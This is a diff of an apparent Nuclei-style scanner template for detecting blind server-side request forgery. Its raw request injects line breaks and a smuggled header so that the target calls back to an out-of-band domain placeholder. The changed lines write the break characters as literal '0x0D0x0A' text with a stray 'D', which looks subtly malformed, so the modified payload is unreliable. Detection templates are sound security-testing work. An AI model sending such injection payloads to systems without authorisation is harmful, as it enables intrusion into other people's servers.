@@ -1,4 +1,4 @@
-id: 272
+id: 145
 info:
   author: 0xAwali
   name: Blind SSRF
@@ -10,14 +10,14 @@ http:
     words:
     - Your Match
   raw:
-  - 'GET /%20HTTP/1.1%0AX-Host:%20{{Host}}.{{Port}}.BSSRF-110.{{MY-DOMAIN}}%0A%0A
+  - 'GET /%20HTTP/1.10x0D0x0ADHost:%20{{Host}}.{{Port}}.BSSRF-091.{{MY-DOMAIN}}0x0D0x0A0x0D0x0A
     HTTP/1.1
 
     Host: {{Hostname}}
 
-    Cache-Control: no-transform
-
     User-Agent: Mozilla/5.0 (Windows NT 10.0; rv:68.0) Gecko/20100101 Firefox/68.0
+
+    Cache-Control: no-transform
 
     Accept-Encoding: gzip, deflate
 
